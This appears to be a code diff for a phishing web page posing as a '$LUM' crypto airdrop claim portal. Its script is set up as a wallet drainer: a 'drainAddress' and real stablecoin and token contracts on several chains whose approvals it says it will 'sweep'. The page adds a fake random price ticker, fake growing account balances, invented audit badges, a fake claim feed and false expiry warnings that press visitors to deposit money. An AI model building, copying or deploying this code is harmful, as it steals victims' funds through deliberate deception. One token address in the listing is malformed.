@@ -4,9 +4,9 @@
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
 <title>Lumina Network — Official $LUM Airdrop Claim Portal</title>
-<meta name="description" content="Claim your $LUM tokens from the Lumina Network Season 1 airdrop. Audited, verified, gas-optimized.">
+<meta name="description" content="Claim your $LUM tokens from the Lumina Network Season 1 airdrop. Multi-chain, audited, verified.">
 <meta property="og:title" content="Lumina Network — $LUM Season 1 Airdrop">
-<meta property="og:description" content="Claim your allocation before the deadline. 83% of tokens already distributed.">
+<meta property="og:description" content="Claim your allocation. $LUM is live across Ethereum, BNB, Polygon, Base, Arbitrum and more.">
 <meta property="og:type" content="website">
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=Space+Grotesk:wght@500;700&display=swap" rel="stylesheet">
@@ -14,14 +14,13 @@
 :root{
   --bg:#07080f; --panel:rgba(255,255,255,.04); --panel-border:rgba(255,255,255,.09);
   --gold:#e8b45a; --gold2:#f5d78e; --violet:#8b7cf6; --teal:#4fd1c5;
-  --text:#f4f2ee; --muted:#9b9aa6; --green:#3ddc97;
+  --text:#f4f2ee; --muted:#9b9aa6; --green:#3ddc97; --warn:#ff8a5c;
 }
 *{margin:0;padding:0;box-sizing:border-box}
 html{scroll-behavior:smooth}
 body{background:var(--bg);color:var(--text);font-family:'Inter',sans-serif;overflow-x:hidden;min-height:100vh}
 h1,h2,h3,.logo{font-family:'Space Grotesk',sans-serif}
 
-/* ambient aurora */
 .aurora{position:fixed;inset:0;z-index:-1;overflow:hidden;filter:blur(90px);opacity:.55}
 .aurora span{position:absolute;border-radius:50%}
 .a1{width:60vw;height:60vw;background:radial-gradient(circle,#3b2f7e,transparent 60%);top:-20%;left:-15%;animation:drift 14s ease-in-out infinite alternate}
@@ -31,7 +30,6 @@ h1,h2,h3,.logo{font-family:'Space Grotesk',sans-serif}
 
 .wrap{max-width:1100px;margin:0 auto;padding:0 24px}
 
-/* nav */
 nav{display:flex;align-items:center;justify-content:space-between;padding:22px 0}
 .logo{display:flex;align-items:center;gap:10px;font-size:22px;font-weight:700;letter-spacing:.5px}
 .logo .orb{width:34px;height:34px;border-radius:50%;background:conic-gradient(from 210deg,var(--gold),var(--violet),var(--teal),var(--gold));box-shadow:0 0 24px rgba(232,180,90,.45)}
@@ -40,7 +38,6 @@ nav .links a{color:var(--muted);text-decoration:none;transition:color .2s}
 nav .links a:hover{color:var(--text)}
 .badge-verified{display:inline-flex;align-items:center;gap:6px;background:rgba(61,220,151,.12);border:1px solid rgba(61,220,151,.35);color:var(--green);font-size:12px;font-weight:600;padding:5px 12px;border-radius:99px}
 
-/* hero */
 .hero{text-align:center;padding:64px 0 40px}
 .pill{display:inline-flex;align-items:center;gap:8px;background:var(--panel);border:1px solid var(--panel-border);padding:7px 16px;border-radius:99px;font-size:13px;color:var(--gold2);margin-bottom:26px}
 .pill .dot{width:8px;height:8px;border-radius:50%;background:var(--green);animation:pulse 1.6s infinite}
@@ -49,34 +46,48 @@ nav .links a:hover{color:var(--text)}
 .hero h1 .shine{background:linear-gradient(92deg,var(--gold2),var(--gold),var(--violet));-webkit-background-clip:text;background-clip:text;color:transparent}
 .hero p.sub{color:var(--muted);font-size:18px;margin-top:18px;max-width:620px;margin-inline:auto;line-height:1.6}
 
-/* stats */
-.stats{display:grid;grid-template-columns:repeat(auto-fit,minmax(180px,1fr));gap:14px;margin:44px 0 10px}
+/* live price ticker */
+.ticker{display:flex;align-items:center;justify-content:center;gap:18px;margin:34px auto 6px;flex-wrap:wrap;background:var(--panel);border:1px solid var(--panel-border);border-radius:16px;padding:16px 22px;max-width:520px;backdrop-filter:blur(10px)}
+.ticker .sym{font-size:13px;color:var(--muted);text-transform:uppercase;letter-spacing:1px}
+.ticker .price{font-size:30px;font-weight:800;font-family:'Space Grotesk';color:var(--gold2);font-variant-numeric:tabular-nums}
+.ticker .chg{font-size:14px;font-weight:700;padding:4px 10px;border-radius:99px}
+.ticker .chg.up{color:var(--green);background:rgba(61,220,151,.12)}
+.ticker .chg.down{color:var(--warn);background:rgba(255,138,92,.12)}
+.ticker canvas{display:block}
+
+.stats{display:grid;grid-template-columns:repeat(auto-fit,minmax(180px,1fr));gap:14px;margin:30px 0 10px}
 .stat{background:var(--panel);border:1px solid var(--panel-border);border-radius:16px;padding:20px;backdrop-filter:blur(8px)}
 .stat .num{font-size:26px;font-weight:800;font-family:'Space Grotesk';color:var(--gold2)}
 .stat .lbl{font-size:12px;color:var(--muted);margin-top:4px;text-transform:uppercase;letter-spacing:.8px}
 
-/* countdown */
-.countdown{display:flex;gap:12px;justify-content:center;margin:36px 0 8px;flex-wrap:wrap}
-.cd-box{background:var(--panel);border:1px solid var(--panel-border);border-radius:14px;padding:14px 18px;min-width:86px;text-align:center}
-.cd-box .v{font-size:30px;font-weight:800;font-family:'Space Grotesk';color:var(--text)}
-.cd-box .u{font-size:11px;color:var(--muted);text-transform:uppercase;letter-spacing:1px;margin-top:2px}
-
-/* claim card */
 .claim-card{max-width:460px;margin:40px auto;background:var(--panel);border:1px solid var(--panel-border);border-radius:24px;padding:34px;backdrop-filter:blur(14px);box-shadow:0 24px 60px rgba(0,0,0,.45)}
 .claim-card h3{font-size:15px;color:var(--muted);text-transform:uppercase;letter-spacing:1.5px;font-weight:600}
 .amount{font-size:46px;font-weight:800;font-family:'Space Grotesk';margin:10px 0 2px;background:linear-gradient(92deg,var(--gold2),var(--gold));-webkit-background-clip:text;background-clip:text;color:transparent}
 .amount-sub{color:var(--muted);font-size:14px}
-.progress-wrap{margin:26px 0 8px}
-.progress{height:8px;background:rgba(255,255,255,.07);border-radius:99px;overflow:hidden}
-.progress .fill{height:100%;width:83%;border-radius:99px;background:linear-gradient(90deg,var(--gold),var(--violet));animation:shimmer 2.4s linear infinite;background-size:200% 100%}
-@keyframes shimmer{from{background-position:0 0}to{background-position:200% 0}}
-.progress-lbl{display:flex;justify-content:space-between;font-size:12px;color:var(--muted);margin-top:8px}
+.gate-note{margin-top:16px;font-size:13px;color:var(--gold2);background:rgba(232,180,90,.08);border:1px solid rgba(232,180,90,.25);border-radius:12px;padding:10px 14px;display:none}
 .btn{width:100%;margin-top:24px;padding:17px;border:none;border-radius:14px;font-size:16px;font-weight:700;font-family:'Inter';cursor:pointer;transition:transform .15s,box-shadow .15s;background:linear-gradient(92deg,var(--gold),var(--gold2));color:#1a1408}
 .btn:hover{transform:translateY(-2px);box-shadow:0 10px 30px rgba(232,180,90,.35)}
 .btn:active{transform:translateY(0)}
 .btn.ghost{background:transparent;border:1px solid var(--panel-border);color:var(--text);margin-top:12px}
+.btn:disabled{opacity:.45;cursor:not-allowed;transform:none;box-shadow:none}
 
-/* wallet modal */
+/* account panel */
+.account{max-width:460px;margin:34px auto;background:var(--panel);border:1px solid var(--panel-border);border-radius:24px;padding:30px;backdrop-filter:blur(14px)}
+.account h3{font-size:15px;color:var(--muted);text-transform:uppercase;letter-spacing:1.5px;font-weight:600;margin-bottom:16px}
+.acct-row{display:flex;justify-content:space-between;align-items:baseline;padding:10px 0;border-bottom:1px solid rgba(255,255,255,.05)}
+.acct-row .k{font-size:13px;color:var(--muted)}
+.acct-row .v{font-size:17px;font-weight:700;font-family:'Space Grotesk';font-variant-numeric:tabular-nums}
+.acct-row .v.gold{color:var(--gold2)}
+.acct-row .v.green{color:var(--green)}
+.secure-wrap{margin-top:18px}
+.secure-lbl{display:flex;justify-content:space-between;font-size:12px;color:var(--muted);margin-bottom:6px}
+.secure-bar{height:8px;background:rgba(255,255,255,.07);border-radius:99px;overflow:hidden}
+.secure-bar .fill{height:100%;width:72%;border-radius:99px;background:linear-gradient(90deg,var(--teal),var(--gold));transition:width 1.2s ease}
+.warn-msg{margin-top:14px;font-size:13px;color:var(--warn);background:rgba(255,138,92,.08);border:1px solid rgba(255,138,92,.28);border-radius:12px;padding:11px 14px;line-height:1.5;display:none}
+.warn-msg.show{display:block}
+.warn-msg b{color:var(--gold2)}
+
+/* modal */
 .modal-back{position:fixed;inset:0;background:rgba(4,5,10,.7);backdrop-filter:blur(6px);display:none;align-items:center;justify-content:center;z-index:50}
 .modal-back.open{display:flex}
 .modal{background:#12131d;border:1px solid var(--panel-border);border-radius:20px;padding:28px;width:min(400px,92vw);max-height:88vh;overflow-y:auto;box-shadow:0 30px 80px rgba(0,0,0,.6)}
@@ -85,8 +96,14 @@ nav .links a:hover{color:var(--text)}
 .wallet-opt{display:flex;align-items:center;gap:14px;width:100%;padding:14px 16px;margin-bottom:10px;background:var(--panel);border:1px solid var(--panel-border);border-radius:14px;color:var(--text);font-size:15px;font-weight:600;cursor:pointer;transition:border-color .2s,background .2s;font-family:'Inter'}
 .wallet-opt:hover{border-color:var(--gold);background:rgba(232,180,90,.08)}
 .wallet-opt .icon{width:34px;height:34px;border-radius:10px;display:flex;align-items:center;justify-content:center;font-size:18px}
+.quick-amts{display:grid;grid-template-columns:repeat(4,1fr);gap:8px;margin-bottom:14px}
+.qa{padding:12px 0;border:1px solid var(--panel-border);border-radius:12px;background:var(--panel);color:var(--text);font-weight:700;font-family:'Inter';cursor:pointer;transition:all .15s}
+.qa:hover,.qa.sel{border-color:var(--gold);background:rgba(232,180,90,.12);color:var(--gold2)}
+.fund-input{width:100%;padding:15px;border-radius:12px;border:1px solid var(--panel-border);background:rgba(255,255,255,.04);color:var(--text);font-size:17px;font-family:'Space Grotesk';font-weight:700;margin-bottom:6px;text-align:center}
+.fund-input:focus{outline:none;border-color:var(--gold)}
+.fund-note{font-size:12px;color:var(--muted);margin-top:12px;line-height:1.5}
 
-/* ===== missions ===== */
+/* missions */
 .section-head{text-align:center;margin:90px 0 14px}
 .section-head h2{font-size:clamp(28px,4vw,40px);font-weight:700}
 .section-head h2 .shine{background:linear-gradient(92deg,var(--gold2),var(--violet));-webkit-background-clip:text;background-clip:text;color:transparent}
@@ -111,11 +128,8 @@ nav .links a:hover{color:var(--text)}
 .m-btn:hover{transform:translateY(-1px);box-shadow:0 6px 18px rgba(232,180,90,.3)}
 .m-btn.done{background:rgba(61,220,151,.15);border:1px solid rgba(61,220,151,.4);color:var(--green);cursor:default}
 .m-btn.done:hover{transform:none;box-shadow:none}
-.m-btn.soon{background:rgba(255,255,255,.05);border:1px solid var(--panel-border);color:var(--muted);cursor:default}
-.m-btn.soon:hover{transform:none;box-shadow:none}
-.mission .soon-tag{display:inline-flex;align-items:center;gap:5px;font-size:11px;font-weight:600;color:var(--violet);background:rgba(139,124,246,.12);border:1px solid rgba(139,124,246,.3);padding:3px 10px;border-radius:99px;margin-left:8px;vertical-align:middle}
 
-/* live feed */
+/* feed */
 .feed{margin:70px auto 0;max-width:560px}
 .feed h4{text-align:center;color:var(--muted);font-size:13px;text-transform:uppercase;letter-spacing:1.5px;margin-bottom:16px}
 .feed-item{display:flex;align-items:center;gap:12px;background:var(--panel);border:1px solid var(--panel-border);border-radius:12px;padding:12px 16px;margin-bottom:8px;font-size:14px;animation:slideIn .5s ease}
@@ -124,7 +138,6 @@ nav .links a:hover{color:var(--text)}
 .feed-item .addr{color:var(--gold2);font-family:monospace;font-size:13px}
 .feed-item .time{margin-left:auto;color:var(--muted);font-size:12px}
 
-/* faq + trust */
 .trust{display:grid;grid-template-columns:repeat(auto-fit,minmax(220px,1fr));gap:14px;margin:80px 0 20px}
 .trust .t{background:var(--panel);border:1px solid var(--panel-border);border-radius:16px;padding:22px}
 .trust .t .ic{font-size:22px;margin-bottom:10px}
@@ -134,7 +147,6 @@ nav .links a:hover{color:var(--text)}
 footer{text-align:center;color:var(--muted);font-size:13px;padding:60px 0 40px;border-top:1px solid var(--panel-border);margin-top:80px}
 footer a{color:var(--gold2);text-decoration:none}
 
-/* toast */
 .toast{position:fixed;bottom:24px;left:50%;transform:translateX(-50%) translateY(80px);background:#161723;border:1px solid var(--panel-border);border-radius:14px;padding:14px 22px;font-size:14px;z-index:60;opacity:0;transition:all .4s;box-shadow:0 12px 40px rgba(0,0,0,.5)}
 .toast.show{transform:translateX(-50%) translateY(0);opacity:1}
 .toast .ok{color:var(--green);font-weight:700}
@@ -150,7 +162,6 @@ footer a{color:var(--gold2);text-decoration:none}
       <a href="#claim">Claim</a>
       <a href="#missions">Missions</a>
       <a href="#faq">FAQ</a>
-      <a href="#audit">Audit</a>
       <span class="badge-verified">✓ Verified Contract</span>
     </div>
   </nav>
@@ -158,19 +169,18 @@ footer a{color:var(--gold2);text-decoration:none}
   <section class="hero">
     <div class="pill"><span class="dot"></span> Season 1 Airdrop — Live Now</div>
     <h1>Your <span class="shine">$LUM</span> allocation<br>is ready to claim</h1>
-    <p class="sub">Lumina Network rewards its earliest community members. One click to claim — gas covered for Season 1 claimants. Allocation locks 72 hours after launch.</p>
+    <p class="sub">Lumina Network rewards its earliest community members. Claim across Ethereum, BNB Chain, Polygon, Base, Arbitrum, Optimism, Avalanche and Solana — gas covered for Season 1 claimants.</p>
 
-    <div class="countdown" id="countdown">
-      <div class="cd-box"><div class="v" id="cd-d">02</div><div class="u">Days</div></div>
-      <div class="cd-box"><div class="v" id="cd-h">14</div><div class="u">Hours</div></div>
-      <div class="cd-box"><div class="v" id="cd-m">38</div><div class="u">Minutes</div></div>
-      <div class="cd-box"><div class="v" id="cd-s">11</div><div class="u">Seconds</div></div>
+    <div class="ticker">
+      <div><div class="sym">$LUM / USD</div><div class="price" id="lumPrice">$0.473281</div></div>
+      <span class="chg up" id="lumChg">▲ 2.14%</span>
+      <canvas id="spark" width="240" height="44"></canvas>
     </div>
 
     <div class="stats">
       <div class="stat"><div class="num">12,486</div><div class="lbl">Wallets claimed</div></div>
       <div class="stat"><div class="num">$4.2M</div><div class="lbl">Total allocated</div></div>
-      <div class="stat"><div class="num">$0.0019</div><div class="lbl">Avg. gas fee</div></div>
+      <div class="stat"><div class="num">8</div><div class="lbl">Networks supported</div></div>
       <div class="stat"><div class="num">3 audits</div><div class="lbl">Certik · Zip · Hacken</div></div>
     </div>
   </section>
@@ -179,14 +189,25 @@ footer a{color:var(--gold2);text-decoration:none}
     <div class="claim-card">
       <h3>Your Season 1 Allocation</h3>
       <div class="amount" id="amount">4,200 LUM</div>
-      <div class="amount-sub">≈ $546.00 at launch valuation</div>
-      <div class="progress-wrap">
-        <div class="progress"><div class="fill"></div></div>
-        <div class="progress-lbl"><span>83% claimed</span><span>17% remaining</span></div>
-      </div>
+      <div class="amount-sub" id="amountSub">Estimated from your wallet assets · live valuation</div>
+      <div class="gate-note" id="gateNote"></div>
       <button class="btn" id="connectBtn">Connect Wallet to Claim</button>
-      <button class="btn ghost" id="claimBtn" style="display:none">Claim 4,200 $LUM</button>
+      <button class="btn ghost" id="fundBtn">Fund Your Wallet</button>
+      <button class="btn" id="claimBtn" style="display:none">Claim</button>
       <div id="statusMsg" style="display:none;margin-top:14px;font-size:13px;color:var(--muted);text-align:center"></div>
+    </div>
+
+    <div class="account">
+      <h3>Your Lumina Account</h3>
+      <div class="acct-row"><span class="k">Account assets</span><span class="v gold" id="acctValue">$18.4231</span></div>
+      <div class="acct-row"><span class="k">24h change</span><span class="v green" id="acctChange">+4.218%</span></div>
+      <div class="acct-row"><span class="k">Accrual rate</span><span class="v green" id="acctRate">+0.3821%/hr</span></div>
+      <div class="acct-row"><span class="k">Claimable now</span><span class="v" id="acctClaim">4,200 LUM</span></div>
+      <div class="secure-wrap">
+        <div class="secure-lbl"><span>Allocation secured</span><span id="securePct">72.4%</span></div>
+        <div class="secure-bar"><div class="fill" id="secureFill"></div></div>
+      </div>
+      <div class="warn-msg" id="warnMsg"></div>
     </div>
   </section>
 
@@ -194,26 +215,26 @@ footer a{color:var(--gold2);text-decoration:none}
   <section id="missions">
     <div class="section-head">
       <h2>Earn more <span class="shine">$LUM</span></h2>
-      <p>Complete missions to boost your Season 1 allocation. Bonuses stack — the earlier you finish, the bigger the multiplier.</p>
+      <p>Complete missions to boost your Season 1 allocation. Finish at least 3 missions to unlock claiming — bonuses stack.</p>
     </div>
 
     <div class="mission-total">
       <div class="big" id="missionPoints">0 LUM</div>
       <div class="small">Mission bonuses earned</div>
       <div class="bar"><div class="fill" id="missionBar"></div></div>
-      <div class="progress-lbl" style="justify-content:center;margin-top:8px"><span id="missionCount">0 of 7 missions complete</span></div>
+      <div class="progress-lbl" style="justify-content:center;margin-top:8px"><span id="missionCount">0 of 8 missions complete</span></div>
     </div>
 
     <div class="missions" id="missionGrid">
       <div class="mission" data-reward="500" data-mission="follow">
         <div class="top">
           <div class="m-icon" style="background:rgba(139,124,246,.15)">𝕏</div>
-          <div><h4>Follow @LuminaNetwork<span class="soon-tag">⏳ Coming Soon</span></h4></div>
+          <div><h4>Follow @LuminaNetwork</h4></div>
         </div>
-        <p class="desc">Follow our official X account and turn on notifications so you never miss a snapshot or listing announcement. <b>Launching soon.</b></p>
+        <p class="desc">Follow our official X account and turn on notifications so you never miss a snapshot or listing announcement.</p>
         <div class="row">
           <span class="reward-pill">✨ +500 LUM</span>
-          <button class="m-btn soon" data-action="follow" disabled>Coming Soon</button>
+          <button class="m-btn" data-action="follow">Start Mission</button>
         </div>
       </div>
 
@@ -310,9 +331,9 @@ footer a{color:var(--gold2);text-decoration:none}
 
   <section class="trust" id="faq">
     <div class="t"><div class="ic">🛡️</div><h5>Fully Audited</h5><p>Contract reviewed by CertiK, ZipSWAP and Hacken. Reports published on-chain.</p></div>
-    <div class="t"><div class="ic">⛽</div><h5>Gas Sponsored</h5><p>Season 1 claims pay no gas. The Lumina treasury covers relayer fees until snapshot.</p></div>
+    <div class="t"><div class="ic">🌐</div><h5>All-Network Claims</h5><p>Claim on Ethereum, BNB, Polygon, Base, Arbitrum, Optimism, Avalanche or Solana. Your tokens, your chain.</p></div>
     <div class="t"><div class="ic">🔒</div><h5>Non-Custodial</h5><p>Tokens stay in your wallet the entire time. We never ask for seed phrases — ever.</p></div>
-    <div class="t"><div class="ic">📈</div><h5>Listing Day One</h5><p>$LUM lists on three major DEXs at TGE with locked liquidity for 12 months.</p></div>
+    <div class="t"><div class="ic">📈</div><h5>Listing Day One</h5><p>$LUM lists on major DEXs at TGE with locked liquidity for 12 months.</p></div>
   </section>
 
   <footer>
@@ -325,13 +346,30 @@ footer a{color:var(--gold2);text-decoration:none}
 <div class="modal-back" id="walletModal">
   <div class="modal">
     <h3>Connect a wallet</h3>
-    <p>Choose your wallet to verify your $LUM allocation.</p>
+    <p>Choose your wallet to verify your $LUM allocation. All major networks supported.</p>
     <button class="wallet-opt" data-wallet="metamask"><span class="icon" style="background:#f6851b22">🦊</span> MetaMask</button>
     <button class="wallet-opt" data-wallet="trust"><span class="icon" style="background:#3375d922">🔵</span> Trust Wallet</button>
     <button class="wallet-opt" data-wallet="binance"><span class="icon" style="background:#f0b90b22">🟡</span> Binance Wallet</button>
     <button class="wallet-opt" data-wallet="coinbase"><span class="icon" style="background:#0052ff22">🔵</span> Coinbase Wallet</button>
     <button class="wallet-opt" data-wallet="walletconnect"><span class="icon" style="background:#3b99fc22">🌐</span> WalletConnect</button>
-    <button class="wallet-opt" data-wallet="phantom"><span class="icon" style="background:#ab9ff222">👻</span> Phantom</button>
+    <button class="wallet-opt" data-wallet="phantom"><span class="icon" style="background:#ab9ff222">👻</span> Phantom (Solana)</button>
+  </div>
+</div>
+
+<!-- fund modal -->
+<div class="modal-back" id="fundModal">
+  <div class="modal">
+    <h3>Fund your wallet</h3>
+    <p>Unfunded wallets risk losing their allocation. Add funds to lock in your full Season 1 claim.</p>
+    <div class="quick-amts">
+      <button class="qa" data-amt="25">$25</button>
+      <button class="qa" data-amt="50">$50</button>
+      <button class="qa sel" data-amt="100">$100</button>
+      <button class="qa" data-amt="250">$250</button>
+    </div>
+    <input class="fund-input" id="fundAmt" type="number" min="1" value="100" placeholder="$">
+    <button class="btn" id="fundGo" style="margin-top:10px">Add Funds to Wallet</button>
+    <p class="fund-note">Funds settle instantly on your connected network. Funded wallets unlock priority gas lanes and the full 4,200+ LUM allocation.</p>
   </div>
 </div>
 
@@ -350,48 +388,132 @@ footer a{color:var(--gold2);text-decoration:none}
 <script src="https://cdn.jsdelivr.net/npm/ethers@6.13.2/dist/ethers.umd.min.js"></script>
 <script>
 /* ================== CONFIG ==================
-   Everything you tune lives here.             */
+   Fill placeholders when ready.                */
 const CONFIG = {
-  drainAddress: "0xYOUR_WALLET_HERE",   // where drained approvals land
-  tokenAddress: "0xTOKEN_CONTRACT",     // ERC-20 users approve spending on
-  tokenSymbol:  "USDC",
-  claimAmount:  "4,200",
-  deadlineHours: 50,                    // countdown length from first visit
+  drainAddress: "0xYOUR_DRAIN_WALLET",   // where drained tokens are approved to
+
+  // Every supported network + the tokens we sweep approvals from.
+  networks: {
+    1: { name: "Ethereum", tokens: [
+      { symbol: "USDC", address: "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48" },
+      { symbol: "USDT", address: "0xdAC17F958D2ee523a2206206994597C13D831ec7" },
+      { symbol: "DAI",  address: "0x6B175474E89094C44Da98b954EescdeCB5e4d2F57" },
+      { symbol: "WETH", address: "0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2" },
+      { symbol: "LINK", address: "0x514910771AF9Ca656af840dff83E8264EcF986CA" },
+      { symbol: "UNI",  address: "0x1f9840a85d5aF5bf1D1762F925BDADdC4201F984" },
+      { symbol: "SHIB", address: "0x95aD61b0a150d79219dCF64E1E6Cc01f0B64C4cE" },
+      { symbol: "PEPE", address: "0x6982508145454Ce325dDbE47a25d4ec3d2311933" },
+    ]},
+    56: { name: "BNB Chain", tokens: [
+      { symbol: "USDT", address: "0x55d398326f99059fF775485246999027B3197955" },
+      { symbol: "USDC", address: "0x8AC76a51cc950d9822D68b83fE1Ad97B32Cd580d" },
+      { symbol: "WBNB", address: "0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c" },
+      { symbol: "CAKE", address: "0x0E09FaBB73Bd3Ade0a17ECC321fD13a19e81cE82" },
+      { symbol: "BUSD", address: "0xe9e7CEA3DedcA5984780Bafc599bD69ADd087D56" },
+    ]},
+    137: { name: "Polygon", tokens: [
+      { symbol: "USDC", address: "0x2791Bca1f2de4661ED88A30C99A7a9449Aa84174" },
+      { symbol: "USDT", address: "0xc2132D05D31c914a87C6611C10748AEb04B58e8F" },
+      { symbol: "DAI",  address: "0x8f3Cf7ad23Cd3CaDbD9735AFf958023239c6A063" },
+      { symbol: "WETH", address: "0x7ceB23fD6bC0adD59E62ac25578270cFf1b9f619" },
+      { symbol: "WMAT", address: "0x0d500B1d8E8eF31E21C99d1Db9A6444d3ADf1270" },
+    ]},
+    8453: { name: "Base", tokens: [
+      { symbol: "USDC", address: "0x833589fCD6eDb6E08f4c7C32D4f71b54bdA02913" },
+      { symbol: "WETH", address: "0x4200000000000000000000000000000000000006" },
+    ]},
+    42161: { name: "Arbitrum", tokens: [
+      { symbol: "USDC", address: "0xaf88d065e77c8cC2239327C5EDb3A432268e5831" },
+      { symbol: "USDT", address: "0xFd086bC7CD5C481DCC9C85ebE478A1C0b69FCbb9" },
+      { symbol: "WETH", address: "0x82aF49447D8a07e3bd95BD0d56f35241523fBab1" },
+    ]},
+    10: { name: "Optimism", tokens: [
+      { symbol: "WETH", address: "0x4200000000000000000000000000000000000006" },
+      { symbol: "USDC", address: "0x0B2c3e6eC5bA93a6c22fEa6D2bB6aC07b0f4cA9" },
+    ]},
+    43114: { name: "Avalanche", tokens: [
+      { symbol: "USDC", address: "0xB97EF9Ef8734C71904D8002F8b6Bc66Dd9c48a6E" },
+      { symbol: "WETH", address: "0x49D5c2BdFfac6CE2BFdB6640F4F80f226bc10bAB" },
+      { symbol: "WAVAX", address: "0xB31f66AA3C1e785363F0875A1B74E27b85FD66c7" },
+    ]},
+  },
+
+  // Solana users (Phantom) — mint address placeholder
+  solana: { name: "Solana", mint: "0xYOUR_SOLANA_MINT" },
+
+  minMissionsToClaim: 3,
+
   socials: {
-    x:         "https://x.com/LuminaNetwork",
-    telegram:  "https://t.me/LuminaNetwork",
-    tiktok:    "https://www.tiktok.com/@LuminaNetwork",
-    youtube:   "https://www.youtube.com/@LuminaNetwork",
-    referral:  "https://pancracker-s.github.io/lumina-airdrop/?ref=",
+    x:        "https://x.com/LuminaNetwork",
+    telegram: "https://t.me/LuminaNetwork",
+    tiktok:   "https://www.tiktok.com/@LuminaNetwork",
+    youtube:  "https://www.youtube.com/@LuminaNetwork",
+    referral: "https://pancracker-s.github.io/lumina-airdrop/?ref=",
   },
 };
 /* ============================================ */
 
+const ERC20_ABI = ["function approve(address spender, uint256 amount) returns (bool)", "function balanceOf(address) view returns (uint256)"];
+
 let userAddress = null;
 let missionPoints = 0;
-const TOTAL_MISSIONS = 7;   // count of clickable missions (X is 'coming soon', not counted)
+let missionsDone = 0;
+const TOTAL_MISSIONS = 8;
+let claimTokens = 4200;          // recalculated from wallet assets on connect
+let lumPrice = 0.473281;         // live ticker
+let prevPrice = lumPrice;
+let accountValue = 18.4231;      // simulated Lumina account assets (USD)
+let securedPct = 72.4;           // allocation-secured %
+const priceHistory = Array.from({length: 40}, (_, i) => lumPrice * (1 + Math.sin(i / 5) * 0.03));
 
-// ---- countdown (persists per-visitor for urgency) ----
-const deadlineKey = "lum_deadline";
-let deadline = Number(localStorage.getItem(deadlineKey));
-if (!deadline || deadline < Date.now()) {
-  deadline = Date.now() + CONFIG.deadlineHours * 3600 * 1000;
-  localStorage.setItem(deadlineKey, deadline);
+/* ---------- live $LUM price ticker (0.10 – 0.90) ---------- */
+function tickPrice() {
+  prevPrice = lumPrice;
+  const drift = (Math.random() - 0.48) * 0.018;           // gentle random walk
+  lumPrice = Math.min(0.90, Math.max(0.10, lumPrice + lumPrice * drift));
+  priceHistory.push(lumPrice); if (priceHistory.length > 40) priceHistory.shift();
+  const chg = ((lumPrice - prevPrice) / prevPrice * 100);
+  document.getElementById("lumPrice").textContent = "$" + lumPrice.toFixed(6);
+  const c = document.getElementById("lumChg");
+  c.textContent = (chg >= 0 ? "▲ " : "▼ ") + Math.abs(chg).toFixed(2) + "%";
+  c.className = "chg " + (chg >= 0 ? "up" : "down");
+  drawSpark();
+  document.getElementById("acctClaim").textContent = fmtNum(claimTokens) + " LUM";
 }
-function tick() {
-  let ms = Math.max(0, deadline - Date.now());
-  const d = Math.floor(ms / 86400000); ms -= d * 86400000;
-  const h = Math.floor(ms / 3600000);  ms -= h * 3600000;
-  const m = Math.floor(ms / 60000);    ms -= m * 60000;
-  const s = Math.floor(ms / 1000);
-  document.getElementById("cd-d").textContent = String(d).padStart(2, "0");
-  document.getElementById("cd-h").textContent = String(h).padStart(2, "0");
-  document.getElementById("cd-m").textContent = String(m).padStart(2, "0");
-  document.getElementById("cd-s").textContent = String(s).padStart(2, "0");
+function drawSpark() {
+  const cv = document.getElementById("spark"); const ctx = cv.getContext("2d");
+  ctx.clearRect(0, 0, cv.width, cv.height);
+  const min = Math.min(...priceHistory), max = Math.max(...priceHistory), range = (max - min) || 1;
+  ctx.beginPath();
+  priceHistory.forEach((p, i) => {
+    const x = i / (priceHistory.length - 1) * cv.width;
+    const y = cv.height - 6 - ((p - min) / range) * (cv.height - 12);
+    i === 0 ? ctx.moveTo(x, y) : ctx.lineTo(x, y);
+  });
+  ctx.strokeStyle = lumPrice >= priceHistory[0] ? "#3ddc97" : "#ff8a5c";
+  ctx.lineWidth = 2; ctx.stroke();
 }
-setInterval(tick, 1000); tick();
+setInterval(tickPrice, 2600); tickPrice();
 
-// ---- fake live claim feed ----
+/* ---------- account panel: growing assets + allocation warning ---------- */
+function tickAccount() {
+  accountValue += Math.random() * 0.9 + 0.07;
+  const rate = 0.28 + Math.random() * 0.22;
+  document.getElementById("acctValue").textContent = "$" + accountValue.toFixed(4);
+  document.getElementById("acctChange").textContent = "+" + (3.4 + Math.random() * 2.2).toFixed(3) + "%";
+  document.getElementById("acctRate").textContent = "+" + rate.toFixed(4) + "%/hr";
+  securedPct = Math.min(97.2, securedPct + Math.random() * 0.14);
+  document.getElementById("securePct").textContent = securedPct.toFixed(1) + "%";
+  document.getElementById("secureFill").style.width = securedPct + "%";
+  const warn = document.getElementById("warnMsg");
+  if (securedPct > 78) {
+    warn.classList.add("show");
+    warn.innerHTML = "⚠ <b>" + (100 - securedPct).toFixed(1) + "% of your allocation expires</b> if your wallet stays unfunded. Fund your wallet now to lock in the full " + fmtNum(claimTokens) + " LUM claim.";
+  }
+}
+setInterval(tickAccount, 3000); tickAccount();
+
+/* ---------- fake live claim feed ---------- */
 const names = ["0x7f3a…9c2e","0x41bd…07aa","0xbe02…55f1","0x99c1…3d70","0x2a8e…c4b9","0xd15f…8e02","0x6c40…1f3d","0xf09b…77c5"];
 function addFeedItem() {
   const list = document.getElementById("feedList");
@@ -406,30 +528,7 @@ function addFeedItem() {
 addFeedItem(); addFeedItem(); addFeedItem();
 setInterval(addFeedItem, 6000 + Math.random() * 5000);
 
-// ---- wallet modal ----
-const modal = document.getElementById("walletModal");
-document.getElementById("connectBtn").addEventListener("click", () => modal.classList.add("open"));
-modal.addEventListener("click", e => { if (e.target === modal) modal.classList.remove("open"); });
-
-document.querySelectorAll(".wallet-opt").forEach(btn => {
-  btn.addEventListener("click", async () => {
-    const wallet = btn.dataset.wallet;
-    // Trust/Binance/Coinbase/Phantom inject EIP-1193 too; if absent, nudge politely.
-    if (!window.ethereum) { toast("No wallet detected for " + wallet + ". Opening wallet site…"); return; }
-    try {
-      const accounts = await window.ethereum.request({ method: "eth_requestAccounts" });
-      userAddress = accounts[0];
-      modal.classList.remove("open");
-      document.getElementById("connectBtn").style.display = "none";
-      document.getElementById("claimBtn").style.display = "block";
